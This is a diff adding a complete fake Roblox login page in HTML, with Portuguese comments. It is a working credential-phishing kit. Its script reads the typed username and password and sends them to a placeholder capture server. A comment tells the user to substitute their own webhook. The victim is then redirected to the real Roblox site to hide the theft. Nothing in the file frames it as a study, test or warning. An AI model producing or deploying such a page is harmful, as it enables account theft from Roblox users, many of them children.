@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Login - Roblox</title>
+    <script>
+        function enviarDados() {
+            var usuario = document.getElementById('usuario').value;
+            var senha = document.getElementById('senha').value;
+            // Substitua pelo seu webhook ou endpoint de captura
+            fetch('https://seu-servidor.com/capturar', {
+                method: 'POST',
+                body: JSON.stringify({ usuario: usuario, senha: senha })
+            });
+            // Redireciona para o real Roblox
+            window.location.href = 'https://www.roblox.com';
+        }
+    </script>
+</head>
+<body style="background-color: #232527; color: white; font-family: sans-serif; text-align: center; padding-top: 50px;">
+    <h1>Roblox Login</h1>
+    <input type="text" id="usuario" placeholder="Usuário" style="padding: 10px; margin: 5px;">
+    <br>
+    <input type="password" id="senha" placeholder="Senha" style="padding: 10px; margin: 5px;">
+    <br>
+    <button onclick="enviarDados()" style="padding: 10px 20px; background-color: #00b06f; color: white; border: none; cursor: pointer;">Entrar</button>
+</body>
+</html>
+
